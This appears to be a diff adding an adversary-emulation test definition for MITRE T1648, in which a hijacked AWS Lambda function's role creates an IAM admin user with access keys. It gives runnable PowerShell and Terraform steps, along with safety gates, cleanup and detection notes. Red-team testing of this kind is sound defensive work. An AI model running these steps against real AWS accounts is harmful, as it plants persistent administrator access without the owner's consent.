@@ -1,0 +1,121 @@
+attack_technique: T1648
+display_name: Serverless Execution
+tactics:
+  - execution
+description: Adversaries run code in serverless functions (Lambda, Azure Functions, Apps Script), often to abuse
+  the function's own permissions.
+defenses:
+  - Least-privilege function roles.
+  - Alerting on function code updates and IAM changes made by function roles.
+tests:
+  - id: a9e9f9b9-5068-4714-ba35-87d8c3a37c01
+    name: Lambda function's code replaced to create an IAM admin user with keys
+    description: Deploys ART's benign Lambda function with Terraform, then replaces its code so that, when invoked,
+      it uses the function's role to create an IAM user T1648-1 with AdministratorAccess and an access key, the way
+      attackers turn a function's permissions into persistent access.
+    source:
+      type: art
+      art_guid: 87a4a141-c2bb-49d1-a604-8679082d8b91
+      art_name: Lambda Function Hijack
+      changes: ART's Terraform and helper script come from the hash-pinned manifest and run from the test's own folder;
+        the AWS profile is used directly (ART saves your keys as a permanent T1648-1 profile in the AWS SDK store);
+        the function's role is ART's, which allows every action, so the test needs confirm_account_change=yes; the
+        new secret key is kept out of reports; runs only when none of ART's fixed names (function T1648-1, role LambdaRole,
+        policy TestLambdaPolicy, user T1648-1) exist; cleanup deletes the user and keys and destroys the Terraform
+        resources, keeping the state if destroy fails.
+    platforms:
+      - aws
+    privilege: user
+    prevalence: uncommon
+    safety:
+      risk: high
+      prod_safe: false
+      destructive: false
+      av_trigger_likely: false
+      network_activity: internet
+    input_arguments:
+      profile:
+        description: AWS profile to use.
+        type: string
+        default: default
+      region:
+        description: Region.
+        type: string
+        default: us-east-2
+      confirm_account_change:
+        description: Set to yes to create an admin IAM user through the function.
+        type: string
+        default: 'no'
+    dependencies:
+      - tool: art-t1648-lambdaattack-ps1
+      - tool: art-t1648-compute-tf
+      - tool: art-t1648-iam-tf
+      - tool: art-t1648-main-tf
+      - tool: art-t1648-storage-tf
+      - tool: art-t1648-variables-tf
+      - check: |-
+          if (-not ((Get-Command Update-LMFunctionCode, Send-SSMCommand -ErrorAction SilentlyContinue) -and (Get-Command terraform -ErrorAction SilentlyContinue))) { exit 1 }
+          Set-AWSCredential -ProfileName "#{profile}"
+          Set-DefaultAWSRegion -Region "#{region}"
+          try { Get-LMFunction -FunctionName "T1648-1" -ErrorAction Stop | Out-Null; exit 1 } catch { }
+          try { Get-IAMUser -UserName "T1648-1" -ErrorAction Stop | Out-Null; exit 1 } catch { }
+          try { Get-IAMRole -RoleName "LambdaRole" -ErrorAction Stop | Out-Null; exit 1 } catch { }
+          exit 0
+        shell: powershell
+        install: Install-Module AWS.Tools.Lambda, AWS.Tools.SimpleSystemsManagement, AWS.Tools.IdentityManagement,
+          AWS.Tools.SecurityToken -Scope CurrentUser -Force
+        description: The AWS Tools modules and Terraform are installed, the profile works, and none of the function,
+          role or user names exist
+    sensitive_output: true
+    execute:
+      shell: powershell
+      command: |
+        if ("#{confirm_account_change}" -ne "yes") { Write-Error "set confirm_account_change=yes to create an admin IAM user through the hijacked function"; exit 1 }
+        $d = Join-Path ([IO.Path]::GetTempPath()) "simtest-T1648"
+        if (-not (Test-Path "$d\terraform.tfstate")) { Remove-Item $d -Recurse -Force -ErrorAction SilentlyContinue }
+        New-Item -ItemType Directory $d -Force | Out-Null
+        Copy-Item "#{tool:art-t1648-lambdaattack-ps1}" "$d\LambdaAttack.ps1" -Force
+        Copy-Item "#{tool:art-t1648-compute-tf}" "$d\compute.tf" -Force
+        Copy-Item "#{tool:art-t1648-iam-tf}" "$d\iam.tf" -Force
+        Copy-Item "#{tool:art-t1648-main-tf}" "$d\main.tf" -Force
+        Copy-Item "#{tool:art-t1648-storage-tf}" "$d\storage.tf" -Force
+        Copy-Item "#{tool:art-t1648-variables-tf}" "$d\variables.tf" -Force
+        $env:AWS_PROFILE = "#{profile}"
+        Set-AWSCredential -ProfileName "#{profile}"
+        Set-DefaultAWSRegion -Region "#{region}"
+        try { Get-STSCallerIdentity | Out-Null } catch { Write-Error "AWS profile #{profile} does not work: $_"; exit 1 }
+        . "$d\LambdaAttack.ps1"
+        Invoke-Terraform -TerraformCommand init -TerraformDirectory $d
+        Invoke-Terraform -TerraformCommand apply -TerraformDirectory $d -TerraformVariables @("profile=#{profile}", "region=#{region}")
+        Set-Location $d
+        Invoke-LambdaAttack -AWSProfile "#{profile}" -AWSRegion "#{region}"
+        $u = Get-IAMUser -UserName "T1648-1" -ErrorAction SilentlyContinue
+        if (-not $u) { Write-Error "the hijacked function did not create the user"; exit 1 }
+        Write-Output "IAM user T1648-1 created by the hijacked Lambda function ($((Get-IAMAccessKey -UserName T1648-1).Count) access key)"
+        exit 0
+      timeout_seconds: 1800
+    success_criteria: The IAM user T1648-1 exists with an access key, created by the function.
+    cleanup:
+      shell: powershell
+      command: |
+        $d = Join-Path ([IO.Path]::GetTempPath()) "simtest-T1648"
+        if (-not (Test-Path $d)) { exit 0 }
+        $env:AWS_PROFILE = "#{profile}"
+        Set-AWSCredential -ProfileName "#{profile}"
+        Set-DefaultAWSRegion -Region "#{region}"
+        . "$d\LambdaAttack.ps1"
+        Remove-MaliciousUser -AWSProfile "#{profile}"
+        if (Test-Path "$d\terraform.tfstate") { $env:TF_VAR_profile = "#{profile}"; $env:TF_VAR_region = "#{region}"; Push-Location $d; terraform destroy -auto-approve -input=false | Out-Null; $rc = $LASTEXITCODE; Pop-Location
+          if ($rc -ne 0) { Write-Error "terraform destroy failed; the state is kept in $d"; exit 1 } }
+        Set-Location ([IO.Path]::GetTempPath())
+        Remove-Item $d -Recurse -Force
+      verify: |-
+        $d = Join-Path ([IO.Path]::GetTempPath()) "simtest-T1648"
+        if (Test-Path $d) { exit 1 } else { exit 0 }
+    analyst_notes:
+      triage: lambda:UpdateFunctionCode followed by invocation and iam:CreateUser / CreateAccessKey / AttachUserPolicy
+        made by a Lambda role (CloudTrail userIdentity of type AssumedRole for the function).
+      false_positives: Deployments update function code; functions creating IAM users never are legitimate.
+    references:
+      - https://attack.mitre.org/techniques/T1648/
+      - https://github.com/redcanaryco/atomic-red-team/blob/master/atomics/T1648/T1648.yaml
